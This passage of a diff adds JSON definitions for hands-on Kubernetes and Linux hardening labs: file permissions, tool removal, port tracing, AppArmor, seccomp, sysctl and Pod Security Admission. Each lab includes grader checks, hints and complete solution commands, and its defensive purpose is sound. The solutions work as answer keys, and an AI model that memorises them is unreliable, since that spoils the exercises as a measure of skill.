+        "text": "`chmod o-w` removes only the world-write bit. `find ... -exec chmod o-w {} \\;` does it for every match.",
+        "cost": 10
+      },
+      {
+        "text": "`find /usr/local /opt /home -nouser` finds files whose owner uid has no entry in /etc/passwd. Redirect it to the report before you change ownership.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "find /usr/local /opt -type f -perm -0002",
+      "find /usr/local /opt -type f -perm -0002 -exec chmod o-w {} \\;",
+      "find /usr/local /opt /home -nouser > /root/orphans.txt",
+      "cat /root/orphans.txt",
+      "find /usr/local /opt /home -nouser -exec chown root:root {} \\;",
+      "find /usr/local /opt /home -nouser"
+    ],
+    "explanation": "World-writable files executed or read by root are one of the oldest privilege escalation paths: a low-privileged user appends a line to `backup.sh` and waits for cron. `find <dirs> -type f -perm -0002` finds them, and `chmod o-w` removes exactly the offending bit without touching the rest (`chmod 755` would also change group permissions that may be needed). Directories such as `/tmp` are world-writable by design but carry the sticky bit (`-perm -1000`), which is why the check is limited to regular files.\n\nOrphaned files (`-nouser`, `-nogroup`) belong to uids that no longer exist. When a new account is created later it may get the same uid and silently inherit them, including SSH keys or shell history. Record them for the incident ticket, then hand them to root or delete them.\n\nCIS Ubuntu benchmark 6.1.10 to 6.1.12 cover exactly these checks. Run them after deleting accounts and as part of regular node audits.",
+    "references": [
+      "https://www.cisecurity.org/benchmark/ubuntu_linux",
+      "https://man7.org/linux/man-pages/man1/find.1.html"
+    ]
+  },
+  {
+    "id": "lab-087",
+    "number": 87,
+    "title": "Strip Build and Debug Tools from the Node",
+    "domain": 3,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 10,
+    "tags": [
+      "host-hardening",
+      "apt",
+      "footprint"
+    ],
+    "summary": "Remove compilers, debuggers and packet sniffers that an attacker would love to find on a node.",
+    "scenario": "An engineer installed a toolchain on `controlplane` while debugging and never removed it. A compiler, a debugger and a packet sniffer on a node let an attacker build exploits, attach to processes and capture traffic.\n\n1. Purge `gcc`, `make`, `gdb`, `strace` and `tcpdump` together with their configuration.\n2. Keep `curl` and `openssl`, which the node's scripts need.",
+    "setup": {
+      "packages": {
+        "gcc": "4:11.2.0-1ubuntu1",
+        "make": "4.3-4.1build1",
+        "gdb": "12.1-0ubuntu1~22.04.2",
+        "strace": "5.16-0ubuntu3",
+        "tcpdump": "4.99.1-3ubuntu0.2"
+      }
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The tools are purged",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " gcc "
+          },
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " make "
+          },
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " gdb "
+          },
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " strace "
+          },
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " tcpdump "
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/bin/gcc",
+            "negate": true
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/bin/make",
+            "negate": true
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/bin/gdb",
+            "negate": true
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/bin/strace",
+            "negate": true
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/bin/tcpdump",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Required tools are still installed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l curl",
+            "matches": "^ii\\s+curl"
+          },
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l openssl",
+            "matches": "^ii\\s+openssl"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`dpkg -l | grep -E 'gcc|make|gdb|strace|tcpdump'` shows what is installed.",
+        "cost": 5
+      },
+      {
+        "text": "`apt-get purge -y gcc make gdb strace tcpdump` removes them and their configuration in one go.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "dpkg -l | grep -E 'gcc|make|gdb|strace|tcpdump'",
+      "apt-get purge -y gcc make gdb strace tcpdump",
+      "dpkg -l | grep -E 'curl|openssl'"
+    ],
+    "explanation": "Every binary on a node is something an attacker can use after an initial foothold (\"living off the land\"). Compilers build kernel exploits on the target, debuggers and `strace` attach to running processes and read their memory (including the kubelet's credentials), and `tcpdump` captures unencrypted traffic on the node's interfaces.\n\nNodes should run the smallest possible image. Build tools belong in CI, and debugging belongs in ephemeral containers (`kubectl debug node/...`) that are removed afterwards. Minimal node operating systems such as Bottlerocket, Flatcar or Talos go further and ship no package manager at all.\n\n`apt-get purge` removes configuration files too, which `apt-get remove` keeps. Afterwards `apt-get autoremove` cleans up libraries that were only installed as dependencies.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/security-checklist/",
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/kubectl-node-debug/"
+    ]
+  },
+  {
+    "id": "lab-088",
+    "number": 88,
+    "title": "Find and Remove the Service Behind an Unknown Port",
+    "domain": 3,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "host-hardening",
+      "footprint",
+      "investigation",
+      "persistence"
+    ],
+    "summary": "Trace an unexpected listening port back to its process and package, then remove it for good.",
+    "scenario": "A port scan of `controlplane` found TCP port **8080** open. Nobody on the team knows what it is.\n\n1. Find the process listening on port 8080 and the Debian package that installed its binary. Write just the package name to `/root/port-8080.txt`.\n2. Remove that package completely, including its configuration.\n3. Port 8080 must be closed now and after a reboot. The API server (6443) and the kubelet (10250) must keep listening.",
+    "setup": {
+      "packages": {
+        "apache2": "2.4.52-1ubuntu4.12"
+      }
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The package is identified",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/port-8080.txt",
+            "pattern": "^apache2\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "It is purged",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "dpkg -l",
+            "notContains": " apache2 "
+          },
+          {
+            "type": "fileExists",
+            "path": "/etc/apache2",
+            "negate": true
+          },
+          {
+            "type": "fileExists",
+            "path": "/usr/sbin/apache2",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Port 8080 stays closed",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "ss -tlnp",
+            "notContains": ":8080 "
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; ss -tlnp",
+            "notContains": ":8080 "
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "Kubernetes ports are still open",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; ss -tlnp",
+            "contains": ":6443 "
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; ss -tlnp",
+            "contains": ":10250 "
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`ss -tlnp | grep 8080` shows the process name and pid.",
+        "cost": 5
+      },
+      {
+        "text": "`systemctl status <name>` shows the full path of the binary. `dpkg -S <path>` names the package that owns it.",
+        "cost": 10
+      },
+      {
+        "text": "`apt-get purge` stops the service, removes the package and deletes its configuration.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "ss -tlnp | grep 8080",
+      "systemctl status apache2",
+      "dpkg -S /usr/sbin/apache2",
+      "echo apache2 > /root/port-8080.txt",
+      "apt-get purge -y apache2",
+      "ss -tlnp"
+    ],
+    "explanation": "The workflow for any unexplained listener is: **port → process → binary → package → owner**. `ss -tlnp` (or `lsof -i :8080`) gives the process and pid, `systemctl status` or `ls -l /proc/<pid>/exe` gives the binary, and `dpkg -S` (or `rpm -qf`) gives the package. Only then decide whether to remove it.\n\nIf no package owns the binary, treat it as a possible compromise rather than a cleanup task: preserve the evidence (binary, process tree, network connections) before stopping anything.\n\nRemoving the package is better than disabling the service, because a later `apt upgrade` or a dependency could start it again. Afterwards confirm with a reboot or at least `ss -tlnp` that the port is closed and that the Kubernetes components are still listening.",
+    "references": [
+      "https://man7.org/linux/man-pages/man8/ss.8.html",
+      "https://manpages.ubuntu.com/manpages/jammy/man1/dpkg-query.1.html"
+    ]
+  },
+  {
+    "id": "lab-089",
+    "number": 89,
+    "title": "Audit Which Pods Run Without AppArmor",
+    "domain": 3,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "apparmor",
+      "audit",
+      "jsonpath",
+      "deployments"
+    ],
+    "summary": "Find every pod that is not confined by AppArmor, report it, and fix the one you own.",
+    "scenario": "Security wants to know which workloads run outside AppArmor. Check all pods in the namespaces `shop`, `blog` and `ops`.\n\n1. Write every pod that runs **unconfined** to `/root/unconfined.txt`, one `namespace/pod-name` per line. A pod is unconfined if a container has the `Unconfined` AppArmor type (at pod or container level) or is privileged.\n2. You own Deployment `cart` in `shop`. Change it so its pods run with the container runtime's default AppArmor profile.\n3. Leave the other workloads as they are: their owners will be contacted.\n\n`/proc/1/attr/current` inside a container shows the profile it really runs with.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: shop\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: blog\n",
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: cart\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: cart\n  template:\n    metadata:\n      labels:\n        app: cart\n    spec:\n      securityContext:\n        appArmorProfile:\n          type: Unconfined\n      containers:\n      - name: cart\n        image: nginx:1.27\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: checkout\n  namespace: shop\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: checkout\n  template:\n    metadata:\n      labels:\n        app: checkout\n    spec:\n      containers:\n      - name: checkout\n        image: nginx:1.27\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: editor\n  namespace: blog\n  labels:\n    app: editor\nspec:\n  securityContext:\n    appArmorProfile:\n      type: Unconfined\n  containers:\n  - name: editor\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: reader\n  namespace: blog\n  labels:\n    app: reader\nspec:\n  containers:\n  - name: reader\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      appArmorProfile:\n        type: RuntimeDefault\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: debugger\n  namespace: ops\n  labels:\n    app: debugger\nspec:\n  containers:\n  - name: debugger\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The report lists the unconfined pods",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/unconfined.txt",
+            "pattern": "^shop/cart-"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/unconfined.txt",
+            "pattern": "^blog/editor$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/unconfined.txt",
+            "pattern": "^ops/debugger$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/unconfined.txt",
+            "pattern": "checkout|reader",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Deployment cart uses the runtime default profile",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "cart",
+            "query": "spec.template.spec.securityContext.appArmorProfile.type",
+            "namespace": "shop",
+            "equals": "RuntimeDefault"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n shop deploy/cart -- cat /proc/1/attr/current",
+            "contains": "cri-containerd.apparmor.d (enforce)"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Other workloads are untouched",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "editor",
+            "query": "spec.securityContext.appArmorProfile.type",
+            "namespace": "blog",
+            "equals": "Unconfined"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "debugger",
+            "query": "spec.containers[0].securityContext.privileged",
+            "namespace": "ops",
+            "equals": true
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl exec -n blog editor -- cat /proc/1/attr/current` prints `unconfined` for an unconfined container.",
+        "cost": 5
+      },
+      {
+        "text": "A JSONPath range prints one line per pod: `kubectl get pods -A -o jsonpath='{range .items[*]}{.metadata.namespace}/{.metadata.name} {.spec.securityContext.appArmorProfile.type} {.spec.containers[*].securityContext}{\"\\n\"}{end}'`.",
+        "cost": 10
+      },
+      {
+        "text": "Pods without any AppArmor field get the runtime default profile, so they are confined. Privileged containers are always unconfined.",
+        "cost": 10
+      },
+      {
+        "text": "`kubectl patch deployment cart -n shop -p '{\"spec\":{\"template\":{\"spec\":{\"securityContext\":{\"appArmorProfile\":{\"type\":\"RuntimeDefault\"}}}}}}'`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "kubectl get pods -n shop -n blog -n ops",
+      "kubectl get pods -A -o jsonpath='{range .items[*]}{.metadata.namespace}/{.metadata.name} {.spec.securityContext.appArmorProfile.type} {.spec.containers[*].securityContext}{\"\\n\"}{end}'",
+      "echo \"shop/$(kubectl get pods -n shop -l app=cart -o jsonpath='{.items[0].metadata.name}')\" > /root/unconfined.txt",
+      "echo blog/editor >> /root/unconfined.txt",
+      "echo ops/debugger >> /root/unconfined.txt",
+      "cat /root/unconfined.txt",
+      "kubectl patch deployment cart -n shop -p '{\"spec\":{\"template\":{\"spec\":{\"securityContext\":{\"appArmorProfile\":{\"type\":\"RuntimeDefault\"}}}}}}'",
+      "kubectl exec -n shop deploy/cart -- cat /proc/1/attr/current"
+    ],
+    "explanation": "On a node with AppArmor enabled, containerd confines every container with `cri-containerd.apparmor.d` unless the pod says otherwise. A container is unconfined when it sets `appArmorProfile.type: Unconfined` (at pod or container level, container wins) or runs `privileged: true`, which always disables AppArmor. The truth is in the kernel: `/proc/1/attr/current` inside the container prints the profile and mode, or `unconfined`.\n\nFor audits at scale, JSONPath ranges or `jq` over `kubectl get pods -A -o json` give a quick inventory, and Pod Security Admission (`baseline` forbids `Unconfined` AppArmor and privileged containers) prevents new ones. Policy engines such as Kyverno or Gatekeeper can also report existing violations.\n\nWhen you fix a Deployment, change the pod template: the controller rolls out new pods and the old ones go away. A bare pod has to be recreated.",
+    "references": [
+      "https://kubernetes.io/docs/tutorials/security/apparmor/",
+      "https://kubernetes.io/docs/reference/kubectl/jsonpath/"
+    ]
+  },
+  {
+    "id": "lab-090",
+    "number": 90,
+    "title": "Capstone: Sandbox an Untrusted Plugin Runner",
+    "domain": 3,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 35,
+    "tags": [
+      "capstone",
+      "apparmor",
+      "seccomp",
+      "kubelet",
+      "sysctl",
+      "persistence"
+    ],
+    "summary": "Combine AppArmor, seccomp, kernel parameters and kubelet hardening to contain a workload that runs third-party code.",
+    "scenario": "Deployment `plugins` in namespace `ext` executes plugins uploaded by customers. Contain it. **Every fix must survive a reboot of `controlplane`.**\n\n1. **AppArmor**: the security team wrote `/root/k8s-plugins`. Install it as `/etc/apparmor.d/k8s-plugins` and load it in **enforce** mode (check the file carefully).\n2. **Workload**: the pods of `plugins` must run with the `k8s-plugins` AppArmor profile and the `RuntimeDefault` seccomp profile, both at pod level. The manifest is `/root/plugins.yaml`.\n3. **Kernel**: unprivileged processes on the node must not be able to create user namespaces.\n4. **Kubelet**: enable `protectKernelDefaults`. The kubelet must run, and keep the vendor file `/etc/sysctl.d/60-vendor.conf`.\n\nInside the pod, writing to `/etc` and opening network connections must fail, and `unshare -r` must be refused.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ext\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: plugins\n  namespace: ext\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: plugins\n  template:\n    metadata:\n      labels:\n        app: plugins\n    spec:\n      securityContext:\n        seccompProfile:\n          type: Unconfined\n      containers:\n      - name: plugins\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n"
+      ],
+      "files": [
+        {
+          "path": "/root/plugins.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: plugins\n  namespace: ext\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: plugins\n  template:\n    metadata:\n      labels:\n        app: plugins\n    spec:\n      securityContext:\n        seccompProfile:\n          type: Unconfined\n      containers:\n      - name: plugins\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\n"
+        },
+        {
+          "path": "/root/k8s-plugins",
+          "content": "#include <tunables/global>\n\nprofile k8s-plugins flags=(attach_disconnected,mediate_deleted,complain) {\n  #include <abstractions/base>\n\n  /** r,\n  /tmp/** rw,\n  /var/plugins/** rw,\n  deny network,\n}\n"
+        },
+        {
+          "path": "/etc/sysctl.d/60-vendor.conf",
+          "content": "# Storage vendor defaults\nvm.swappiness = 20\nkernel.panic = 0\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "k8s-plugins is enforced after a reboot",
+        "checks": [
+          {
+            "type": "apparmorLoaded",
+            "profile": "k8s-plugins",
+            "mode": "enforce"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; kubectl exec -n ext deploy/plugins -- cat /proc/1/attr/current",
+            "contains": "k8s-plugins (enforce)"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The plugin pods are confined at pod level",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "plugins",
+            "query": "spec.template.spec.securityContext.appArmorProfile.localhostProfile",
+            "namespace": "ext",
+            "equals": "k8s-plugins"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "plugins",
+            "query": "spec.template.spec.securityContext.seccompProfile.type",
+            "namespace": "ext",
+            "equals": "RuntimeDefault"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; kubectl get pods -n ext -l app=plugins",
+            "contains": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The sandbox holds",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ext deploy/plugins -- touch /etc/evil",
+            "contains": "denied"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ext deploy/plugins -- wget -qO- http://example.com",
+            "contains": "Permission denied"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ext deploy/plugins -- unshare -r whoami",
+            "contains": "not permitted"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ext deploy/plugins -- touch /var/plugins/cache",
+            "notContains": "denied"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "User namespaces are blocked on the node",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; sysctl -n kernel.unprivileged_userns_clone",
+            "matches": "^0\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o5",
+        "text": "The kubelet protects kernel defaults and survives a reboot",
+        "checks": [
+          {
+            "type": "kubeletLoaded",
+            "query": "protectKernelDefaults",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; systemctl is-active kubelet",
+            "matches": "^active"
+          },
+          {
+            "type": "fileExists",
+            "path": "/etc/sysctl.d/60-vendor.conf"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; sysctl -n vm.swappiness",
+            "matches": "^20\\s*$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "The profile's `flags=(...)` contain `complain`. Remove it, or the profile only logs.",
+        "cost": 15
+      },
+      {
+        "text": "`kubectl apply -f /root/plugins.yaml` after editing rolls the Deployment. Pod level is `spec.template.spec.securityContext`.",
+        "cost": 10
+      },
+      {
+        "text": "`kernel.unprivileged_userns_clone = 0` and the kubelet's values (`kernel.panic = 10`) go into a sysctl file that sorts after `60-vendor.conf`.",
+        "cost": 15
+      },
+      {
+        "text": "Restart the kubelet after the sysctl values are applied, and check `journalctl -u kubelet` if it fails.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "sed 's/,complain)/)/' /root/k8s-plugins > /etc/apparmor.d/k8s-plugins",
+      "apparmor_parser -r /etc/apparmor.d/k8s-plugins",
+      "aa-status | grep k8s-plugins",
+      "cat <<'EOF' > /root/plugins.yaml\napiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: plugins\n  namespace: ext\nspec:\n  replicas: 1\n  selector:\n    matchLabels:\n      app: plugins\n  template:\n    metadata:\n      labels:\n        app: plugins\n    spec:\n      securityContext:\n        seccompProfile:\n          type: RuntimeDefault\n        appArmorProfile:\n          type: Localhost\n          localhostProfile: k8s-plugins\n      containers:\n      - name: plugins\n        image: busybox:1.36\n        command: [\"sleep\", \"3600\"]\nEOF",
+      "kubectl apply -f /root/plugins.yaml",
+      "printf 'kernel.unprivileged_userns_clone = 0\\nkernel.panic = 10\\n' > /etc/sysctl.d/90-cks.conf",
+      "sysctl --system",
+      "echo 'protectKernelDefaults: true' >> /var/lib/kubelet/config.yaml",
+      "systemctl restart kubelet",
+      "systemctl is-active kubelet",
+      "kubectl exec -n ext deploy/plugins -- cat /proc/1/attr/current"
+    ],
+    "explanation": "No single control contains untrusted code. This lab layers four of them:\n\n- **AppArmor** restricts what files the process can touch and blocks networking. A profile in complain mode only logs, so always check the flags of a profile you did not write and confirm the mode with `aa-status` or `/proc/1/attr/current`.\n- **Seccomp** `RuntimeDefault` blocks dangerous syscalls such as `unshare`, `mount`, `keyctl` and `bpf`. The workload ran `Unconfined` before, which removed that layer.\n- **Kernel parameters** close escape routes for every process on the node, including other pods that still run unconfined.\n- **The kubelet** with `protectKernelDefaults` stops running if those parameters drift instead of silently changing them.\n\nPersistence is part of the job: profiles in `/etc/apparmor.d`, kernel settings in `/etc/sysctl.d` (with a file that sorts after vendor files), and the kubelet configuration on disk. Verify with a reboot. For workloads that run truly hostile code, go one step further and use a sandboxed runtime such as gVisor through a RuntimeClass.",
+    "references": [
+      "https://kubernetes.io/docs/tutorials/security/apparmor/",
+      "https://kubernetes.io/docs/tutorials/security/seccomp/",
+      "https://kubernetes.io/docs/reference/config-api/kubelet-config.v1beta1/"
+    ]
+  },
+  {
+    "id": "lab-091",
+    "number": 91,
+    "title": "Enforce the Baseline Pod Security Standard",
+    "domain": 4,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 10,
+    "tags": [
+      "pss",
+      "pod-security-admission",
+      "namespaces"
+    ],
+    "summary": "Turn on Pod Security Admission for a namespace and clean up the pod that already breaks the rules.",
+    "scenario": "Namespace `team-a` has no Pod Security settings, and someone runs a privileged pod `node-debugger` in it.\n\n1. Enforce the **baseline** Pod Security Standard on `team-a`, pinned to version `v1.31`.\n2. Also **warn** about anything that would violate **restricted** (latest version), so the team sees what to fix next.\n3. Enforcement does not touch running pods. Delete `node-debugger` yourself.\n\nApplying `/root/node-debugger.yaml` again must be rejected. Pod `web` must keep running.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: team-a\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: node-debugger\n  namespace: team-a\n  labels:\n    app: node-debugger\nspec:\n  containers:\n  - name: node-debugger\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: team-a\n  labels:\n    app: web\nspec:\n  containers:\n  - name: web\n    image: nginx:1.27\n"
+      ],
+      "files": [
+        {
+          "path": "/root/node-debugger.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: node-debugger\n  namespace: team-a\n  labels:\n    app: node-debugger\nspec:\n  containers:\n  - name: node-debugger\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n    securityContext:\n      privileged: true\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "team-a enforces baseline v1.31 and warns about restricted",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "team-a",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "baseline"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "team-a",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce-version']",
+            "equals": "v1.31"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "team-a",
+            "query": "metadata.labels['pod-security.kubernetes.io/warn']",
+            "equals": "restricted"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The privileged pod is gone and cannot come back",
+        "checks": [
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "node-debugger",
+            "namespace": "team-a",
+            "negate": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl apply -f /root/node-debugger.yaml",
+            "contains": "violates PodSecurity \"baseline:v1.31\": privileged"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Pod web still runs",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "web",
+            "query": "status.phase",
+            "namespace": "team-a",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Pod Security Admission is configured with namespace labels: `pod-security.kubernetes.io/<mode>=<level>` and `pod-security.kubernetes.io/<mode>-version=<version>`.",
+        "cost": 5
+      },
+      {
+        "text": "`kubectl label ns team-a pod-security.kubernetes.io/enforce=baseline pod-security.kubernetes.io/enforce-version=v1.31 pod-security.kubernetes.io/warn=restricted`.",
+        "cost": 10
+      },
+      {
+        "text": "Labelling prints a warning for existing pods that violate the new level, but does not delete them.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl label ns team-a pod-security.kubernetes.io/enforce=baseline pod-security.kubernetes.io/enforce-version=v1.31 pod-security.kubernetes.io/warn=restricted",
+      "kubectl delete pod node-debugger -n team-a",
+      "kubectl apply -f /root/node-debugger.yaml"
+    ],
+    "explanation": "Pod Security Admission (PSA) is built into the API server and has been stable since v1.25. It checks pods against three standards: **privileged** (no restrictions), **baseline** (blocks known privilege escalations: privileged containers, host namespaces, hostPath volumes, hostPorts, extra capabilities, unconfined AppArmor, unsafe sysctls) and **restricted** (baseline plus non-root, no privilege escalation, `drop: [\"ALL\"]` and a seccomp profile).\n\nEach namespace chooses a level per mode: `enforce` rejects violating pods, `warn` returns a warning to the client, and `audit` adds an annotation to the audit log. Pin `enforce-version` to the cluster's minor version so that an upgrade that tightens a standard does not suddenly reject workloads; review and bump it after upgrades.\n\nEnforcement only applies when a pod is created or updated. Existing pods keep running, and the API server only lists them in a warning when you set the label, so delete or fix them yourself.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/pod-security-admission/",
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/"
+    ]
+  },
+  {
+    "id": "lab-092",
+    "number": 92,
+    "title": "Make a Deployment Pass the Restricted Standard",
+    "domain": 4,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "pss",
+      "restricted",
+      "deployments",
+      "securitycontext"
+    ],
+    "summary": "Read the FailedCreate events of a Deployment in a restricted namespace and fix its pod template until pods start.",
+    "scenario": "Namespace `payments` enforces the **restricted** Pod Security Standard. Deployment `api` was applied from `/root/api.yaml`, but none of its 2 replicas exist.\n\n1. Find out why no pods are created.\n2. Change the Deployment so it complies with restricted and both replicas run. You may change the image to `nginxinc/nginx-unprivileged:1.27`, which serves on port 8080 as user 101. Set the pod-wide fields at pod level.\n3. Do not weaken the namespace's Pod Security labels.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: payments\n  labels:\n    pod-security.kubernetes.io/enforce: \"restricted\"\n    pod-security.kubernetes.io/enforce-version: \"latest\"\n",
+        "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: payments\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: nginx:1.27\n        ports:\n        - containerPort: 80\n"
+      ],
+      "files": [
+        {
+          "path": "/root/api.yaml",
+          "content": "apiVersion: apps/v1\nkind: Deployment\nmetadata:\n  name: api\n  namespace: payments\nspec:\n  replicas: 2\n  selector:\n    matchLabels:\n      app: api\n  template:\n    metadata:\n      labels:\n        app: api\n    spec:\n      containers:\n      - name: api\n        image: nginx:1.27\n        ports:\n        - containerPort: 80\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Both replicas run",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "status.readyReplicas",
+            "namespace": "payments",
+            "equals": 2
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl get pods -n payments -l app=api",
+            "contains": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod template is restricted-compliant",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.securityContext.runAsNonRoot",
+            "namespace": "payments",
+            "equals": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Deployment",
+            "name": "api",
+            "query": "spec.template.spec.securityContext.seccompProfile.type",
+            "namespace": "payments",
